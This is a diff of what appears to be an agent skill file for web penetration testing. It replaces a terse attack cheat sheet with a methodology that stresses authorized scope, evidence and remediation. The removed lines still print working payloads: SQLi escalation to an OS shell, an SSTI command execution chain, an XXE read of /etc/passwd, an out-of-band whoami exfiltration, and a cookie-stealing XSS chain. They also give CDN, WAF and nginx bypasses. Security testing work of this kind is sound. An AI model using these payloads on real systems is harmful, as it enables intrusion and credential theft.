@@ -1,81 +1,148 @@
 ---
 name: web-attack-methods
 description: >-
-  Web全栈攻击:SQLi/命令注入/SSTI/XSS/SSRF/NoSQL,认证JWT/OAuth/SAML,LFI/上传,Tomcat/WS/STOMP/XFF/PATH_INFO/CDN502/网宿JS挑战绕过。Use when testing Web injection, auth bypass, server-side, WAF/CDN bypass.
+  PanghuSec Web 应用测试手册：注入类、身份与授权类、服务端文件与路径类、
+  以及 CDN/WAF 边缘层差异类问题的判定与取证。Use when probing a web
+  target for injection, auth flaws, server-side issues, or edge filtering.
 metadata:
-  tags: [渗透测试, penetration-testing, 红队]
+  tags:
+    - web-security
+    - penetration-testing
 ---
 
-## Web 攻击手法（注入 / 认证 / 服务端 / 杂项 / CDN）
+# Web 应用测试（PanghuSec）
 
-```
-=== Web注入 ===
-SQLi: sqlmap -u URL --technique=BEUSTQ --risk=3 --level=5 --os-shell | 手测 ' OR 1=1-- / ' AND SLEEP(5)--
-  绕过 SEL/**/ECT,大小写,CHAR() | 升级 OUTFILE→webshell / xp_cmdshell / UDF
-命令注入: ; | && $(cmd) `cmd` %0a | 绕空格$IFS,绕cat用tac/nl | OOB ;nslookup $(whoami).OOB
-SSTI: {{7*7}}Jinja2 ${7*7}FreeMarker #{7*7}Ruby | Jinja2 {{config.__class__.__init__.__globals__['os'].popen('id').read()}}
-XSS: HTML/属性/JS/href/DOM/SVG | 绕CSP用JSONP/AngularJS CDN | XXE: <!ENTITY xxe SYSTEM "file:///etc/passwd">/"http://OOB/"
-🚨Stored XSS via WebSocket/STOMP聊天: 客服系统(OCS/LiveChat)的agent面板常用innerHTML/v-html渲染visitor消息(Vue domProps innerHTML)
-  攻击链: visitor STOMP连接→发含<img src=x onerror=fetch(...)>的消息→agent打开对话→XSS在agent浏览器执行→偷cookie/token/localStorage
-  关键: agent浏览器通常能出网(不受后端air-gap限制)! payload目标: document.cookie + localStorage + fetch(admin API).then(exfil)
-  绕过: mf:1(visitor身份)的消息, tp:0(文本类型)内容直接innerHTML; 图片消息用url字段(<img src>)不走innerHTML
-SSRF: 绕IP 2130706433/[::1]/nip.io/#@ | 云元数据169.254.169.254 | Redis gopher://127.0.0.1:6379/_
-NoSQL: {"password":{"$ne":""}} / {"$regex":"^a"}
+本手册只回答四个问题：何时启用、凭什么判定成立、要留什么证据、
+结论往哪里走。所有探测均以授权范围为前提，优先用无害标记验证，
+不以破坏数据或拖垮服务作为证明手段。
 
-=== 认证授权 ===
-认证绕过: admin'-- | 密码重置(可预测token/Host头注入) | MFA绕过(跳过/爆破4-6位) | X-Forwarded-For轮换IP
-IDOR: 换资源ID水平越权 | 批量赋值 {"role":"admin","isAdmin":true}
-JWT: jwt_tool -X a(alg none/RS256→HS256) | -C爆弱密钥 | kid注入 | jku/x5u远程密钥
-401/403绕过: /admin/ /Admin /%2561dmin /admin;/ /admin..;/ | X-Original-URL/X-Rewrite-URL/X-Forwarded-For:127.0.0.1
-OAuth/OIDC: redirect_uri操纵(替换/后缀/@混淆/路径穿越) | state缺失→CSRF | PKCE降级 | id_token套JWT全攻击
-SAML: XSW签名包装(SAML Raider) | 签名剥离 | 注释截断 admin<!---->@evil | Golden SAML(IdP私钥)
+## 触发场景
 
-=== 服务端 ===
-LFI: ../../../etc/passwd | php://filter读源码 | data:// expect:// phar:// | RCE链:日志投毒/会话投毒/phar反序列化
-文件上传: shell.php.jpg/.PHP/.php./%00 | .htaccess改解析 | GIF89a magic bytes | ImageMagick/Ghostscript
-🚨Spring Boot Actuator路径穿越绕过认证拦截器: 拦截器匹配/api/*但actuator白名单→/actuator/../api/v1/endpoint绕过拦截器到达受保护端点
-  原理: Spring Security/自定义拦截器对路径匹配在规范化前,Tomcat对路径规范化后路由→路径穿越绕过拦截器但到达目标Servlet
-  验证: /actuator/health返回200(白名单)→/actuator/../target路径也返回200(绕过)vs直接/target返回403/sign is empty(被拦截) | /actuator/health/../../target(模板路径{*path}穿越)
-  sign验证弱点: 很多自定义sign校验只检查header非空(sign:任意值+expTime:任意数字即通过)→发现code:500而非"sign is empty"=验证通过了 | 快检:sign:0或sign:aaa从"sign is empty"变500=只检非空
-  升级: 绕过后结合X-HTTP-Method-Override: POST让GET请求触发POST处理器(某些Spring配置支持)
+- 已确认目标为 HTTP/HTTPS 应用，且攻击面测绘给出了入口清单
+  （域名、路径、参数、认证方式、边缘层指纹）。
+- 出现下列任一信号时对应启用相应小节：参数回显或报错、登录与
+  令牌机制、文件上传/下载、URL 拉取类功能、模板渲染、聊天或
+  客服类实时通道、CDN 拦截页与源站响应不一致。
+- 若框架与版本已被识别，先走 `component-vuln-intel` 查已知问题，
+  再回到本手册做手工确认，避免重复劳动。
 
-=== Web杂项 ===
-🚨Tomcat ..;/ 绕过nginx路径限制: nginx不解析URL中的;(视为路径一部分)但Tomcat把..;/当路径穿越:
-  /api/v1/v/..;/admin/path → nginx匹配/api/v1/v/(放行) → Tomcat解析为/admin/path(穿越!)
-  验证: 正常/admin返回nginx 403, 用/api/v1/v/..;/admin返回Tomcat 404 = 绕过成功
-  限制: Spring MVC DispatcherServlet路由独立于文件系统,只能访问同war内静态文件/非MVC路径
-  组合: 配合Spring4Shell写入的JSP webshell, 或访问actuator端点
-🚨WebSocket/STOMP帧绕过nginx方法限制: nginx对POST /api/v1/a/login返回405,但WebSocket升级后STOMP帧不受限:
-  1. GET /api/v1/v/ws/{3位}/{8位随机}/websocket → 101 Upgrade (走visitor路径绕过)
-  2. STOMP CONNECT → STOMP SEND destination:/app/a/login → 直达Spring后端
-  SockJS XHR替代: POST .../xhr_send发STOMP帧(204=成功), 不需真正WebSocket
-  坑: CDN快速断开("Another connection still open"), 用raw socket比websocket库更稳
-🚨X-Forwarded-For绕过应用层IP黑名单: CDN信任XFF头, 应用从XFF取客户端IP做黑名单检查:
-  有效: X-Forwarded-For: 1.1.1.1 | X-Forwarded-For: 127.0.0.1, 10.0.0.1
-  无效: X-Real-IP, X-Client-IP, CF-Connecting-IP, True-Client-IP, Forwarded
-  检测: 响应含 {code:10010, msg:"黑名单"} 且data字段是你的真实IP
-🚨PATH_INFO nginx deny bypass: nginx deny .php文件(返回146B nginx 404)但PHP-FPM通过PATH_INFO仍可达:
-  /denied/file.php → 404|146(nginx拦截) | /denied/file.php/ → 16B "File not found."(PHP-FPM执行!)
-  /denied/file.php/x → 同上。PHP-FPM返回"File not found."说明请求穿透了nginx deny到了PHP-FPM(只是脚本路径不对)
-  利用: 如果PHP配置cgi.fix_pathinfo=1(默认), /uploads/shell.jpg/x.php → PHP执行shell.jpg! | 确认存在后找FPM实际docroot(可能与nginx不同)
-  识别: nginx deny返回固定大小(146B标准404), PHP-FPM返回16B "File not found." → 大小差异即突破信号
-🚨响应大小指纹(隐藏文件发现): CMS catch-all路由返回固定大小首页(如44004B), nginx真实404返回146B
-  文件存在但被deny: 返回146B(nginx 404) | 文件不存在: 返回catch-all大小(44004B) | → 146B=文件确实存在!
-  方法: 批量扫描路径,按响应大小分类: catch-all=不存在, nginx404=存在但被禁, 其他大小=可访问
-WAF绕过决策树: 编码→协议级→路径→变异→IP伪造→走私 | CORS: Origin反射+Credentials:true
-🚨CDN 502绕过(URL模式过滤): CDN对admin路径返回502时,HTTP编码/走私/方法变换全无效→换协议:
-  ①WebSocket升级: CDN通常只过滤HTTP响应,WS路径可能不在过滤规则中。/api/v1/a/ws/返回200而/api/v1/a/doLogin返回502=WS路径不受过滤
-  ②找源站IP直连: DNS历史/证书透明/SNI扫描/同子网扫描/邮件头Return-Path/Shodan指纹匹配/CDN回源配置泄露/唯一错误页面指纹→绕过CDN直连后端
-  ③非标端口: 扫CDN节点全端口,某些端口可能代理不同后端或过滤规则不同(如8085暴露actuator)
-  ④路径穿越: /api/v1/v/..;/a/doLogin让Tomcat路由到admin但CDN可能不识别(注意:CDN仍可能过滤响应)
-  ⑤泛解析识别: 所有子域名解析到CDN=通配符DNS,不是真实记录。用114.114.114.114/8.8.8.8对比结果
-🚨WSCN/网宿CDN JS挑战识别与绕过: 响应含`_jsc_ch_conf`+`ws_sec_page.js`=网宿JS挑战(非WAF拦截)
-  特征: cv:".域名",mt:"jhsq987",chType/chTs/chID/chHash字段 | 403页6000+字节含"Embed Iframe"
-  绕过: CDN只对特定path白名单(如/c/)不做挑战→用Spring Boot ..;/ traversal(`/c/..;/target_path`)穿透到后端其他路由
-  识别后端框架: JSON错误`{"timestamp":...,"status":...,"error":...,"path":...}`=Spring Boot | 405=路由存在但方法错
+## 判定标准
 
-=== CDN绕过(目标藏在CDN后,admin接口被502) ===
-CDN 502分析: 区分URL模式过滤(时序固定~0.3s,所有方法/编码/端口/节点都502)vs响应内容过滤vs后端挂了
-  关键判断: 路径穿越(`/api/v1/v/..;/a/doLogin`)如果返回Tomcat 404=穿透CDN到后端,返回502=CDN URL模式拦截
-  nginx 502 vs CDN PWS 502: nginx=边缘层反代挂了, PWS=CDN全局策略
-```
+### 注入类
+
+- SQL 注入：以布尔差分、时间差分、报错差分三者之一稳定复现
+  为准；单次超时不算。自动化工具（如 sqlmap）只作辅助，
+  结论须有手工最小请求支撑。升级方向（读文件、写文件、
+  命令执行）逐级单独验证，不默认成立。
+- 命令注入：分隔符与命令替换类输入能让服务端执行可控命令时
+  成立；无回显时用带外回调（DNS/HTTP）确认，回调域名须为
+  本次测试专属。
+- 模板注入（SSTI）：先用算术表达式探针区分引擎，再确认能否
+  触达对象图；仅表达式被求值记为「模板注入可达」，能执行
+  命令才记为远程代码执行。
+- 跨站脚本（XSS）：按落点分 HTML、属性、脚本、链接、DOM、
+  SVG 等上下文分别判定；存储型须证明在另一会话/另一角色
+  浏览器中执行。客服类系统要特别检查访客消息在坐席端是否
+  以 HTML 方式渲染（如 innerHTML / v-html），以及实时通道
+  （WebSocket/STOMP）投递的消息与普通接口是否走同一净化路径。
+- XML 外部实体（XXE）：外部实体被解析且能读本地文件或触发
+  带外请求时成立；仅报错不成立。
+- NoSQL 注入：操作符对象（如不等于、正则匹配）被后端接受
+  并改变查询语义时成立，须与正常凭据失败做对照。
+- 服务端请求伪造（SSRF）：服务端按攻击者给定的地址发起请求
+  时成立；用十进制整数、IPv6 回环、通配解析域名、URL 混淆
+  等等价写法测试过滤强度。云元数据地址与内网服务只做
+  可达性证明，取到凭据须立即停手并上报，不继续使用。
+
+### 身份与授权类
+
+- 认证绕过：登录注入、重置令牌可预测、重置流程信任 Host
+  头、多因素校验可跳过或验证码空间过小，均须以「未持有
+  合法凭据却进入受保护功能」为成立标准。
+- 越权：替换资源标识能读到他人数据为水平越权；提交额外
+  字段（如角色标记）被后端采纳为批量赋值。两者都要留
+  本人资源与他人资源的对照响应。
+- JWT：依次检查空算法、非对称改对称、弱密钥可爆破、kid
+  注入、jku/x5u 指向外部密钥；改动后令牌被服务端接受
+  才算成立。
+- 路径型 401/403 绕过：大小写、尾斜杠、双重编码、分号
+  路径参数、点段穿越等变体与重写类请求头（Original-URL、
+  Rewrite-URL、Forwarded-For）逐项试，判定看是否真正到达
+  受保护处理器，而非只换了错误页。
+- OAuth/OIDC：重定向地址校验（替换、后缀、@ 混淆、路径
+  穿越）、state 缺失、PKCE 降级、id_token 本身的 JWT
+  问题，逐项独立判定。
+- SAML：签名包装、签名剥离、注释截断、IdP 私钥泄露导致
+  的伪造断言，均以服务端接受伪造身份为准。
+
+### 服务端文件与路径类
+
+- 本地文件包含：目录穿越读到预期外文件成立；PHP 场景再
+  看 filter/data/expect/phar 等包装器与日志投毒、会话
+  投毒、phar 反序列化等升级链，每条链单独取证。
+- 文件上传：双扩展名、大小写、尾点、空字节、解析配置
+  文件（如 .htaccess）、图片魔数伪装、图像处理组件漏洞
+  分别验证；「上传成功」不等于「可执行」，须证明文件被
+  以代码方式解析，或明确记录只能静态访问这一边界。
+- Spring 类路径规范化差异：当白名单路径与受保护路径并存
+  时，测试在白名单前缀后加穿越段能否到达受保护端点；
+  判定用三方对照——白名单路径正常、受保护路径被拒、
+  穿越写法放行。自定义签名校验要区分「只查非空」与
+  「真正验签」：任意值与空值返回不同错误码即是线索。
+  方法覆盖头（如 X-HTTP-Method-Override）能否让 GET
+  触发 POST 处理器，单独验证。
+
+### 边缘层与解析差异类
+
+- Tomcat 分号路径参数：反向代理不理解 `..;/` 而后端将其
+  当穿越时，代理的放行前缀与后端实际路由会错位；用
+  「直达被拒、穿越写法得到后端原生 404 或正常响应」
+  作为穿透证据，并注意 MVC 路由与静态资源路由的边界。
+- 实时通道绕过方法限制：代理对管理接口限方法时，检查
+  WebSocket 升级与 SockJS 传输端点是否把帧直送后端；
+  连接不稳时优先考虑原始套接字而非现成库。
+- 转发头与 IP 名单：逐个试 Forwarded-For 等头，确认应用
+  究竟信任哪一个；响应里回显的「客户端 IP」是最直接的
+  判定依据，未被采信的头不要反复试。
+- PATH_INFO 与拒绝规则：代理拒绝某扩展名、但后端按
+  PATH_INFO 仍可达时，响应体大小与文案的差分（代理
+  标准 404 对后端 FastCGI 的简短提示）就是穿透信号；
+  若 fix_pathinfo 类配置开启，上传目录中的伪装文件
+  可能被当脚本执行，须单独确认。
+- 响应大小指纹：全站兜底路由返回固定大小页面时，按响应
+  大小分类批量探测，可区分「不存在」「存在但被拒」
+  「可访问」三类路径；先用随机路径标定兜底大小。
+- WAF 绕过按层推进：编码、协议层、路径层、载荷变异、
+  来源伪造、请求走私，逐层记录哪层有效；CORS 问题以
+  Origin 反射且允许凭据为准。
+- CDN 拦截分析：先分清是按 URL 模式拦截、按响应内容
+  拦截，还是源站本身故障——看时延是否恒定、换方法/
+  编码/节点是否一致、穿越写法返回的是边缘层错误还是
+  后端原生错误。处置方向依次为：实时通道等未覆盖路径、
+  非标准端口、寻找源站直连（历史 DNS、证书透明、邮件
+  头、指纹匹配）、路径穿越。JS 挑战页（如网宿类）与
+  WAF 拦截页要分开识别：挑战页有固定脚本与字段特征，
+  且常只对部分路径放行，可结合穿越写法确认后端框架。
+
+## 证据要求
+
+- 每条结论附最小复现请求与响应摘录，并附一条对照请求
+  （正常输入或直达路径）证明差分真实存在。
+- 带外验证记录回调时间、来源与专属标记；时间型验证
+  记录多次样本而非单次读数。
+- 明确标注验证深度：仅可达、已读数据、已执行命令、
+  仅静态访问，四者不得混写。
+- 涉及私钥、云凭据、他人数据的证据只留必要摘要，
+  原文不进报告正文。
+
+## 处置出口
+
+- 成立且影响明确：写入项目事实库，附证据与修复建议
+  （参数化查询、输出编码、服务端授权校验、路径规范化
+  后再鉴权、边缘与源站规则对齐等），转入报告。
+- 只有线索未复现：标记为待验证，写清已试变体与下一步，
+  不得按漏洞上报。
+- 边缘层拦截导致无法判定：转 `attack-surface-recon`
+  补源站与端口信息，或记录为受阻项并说明已排除的绕法。
+- 发现的是组件已知漏洞：回链 `component-vuln-intel`
+  的情报记录，避免同一问题重复建单。
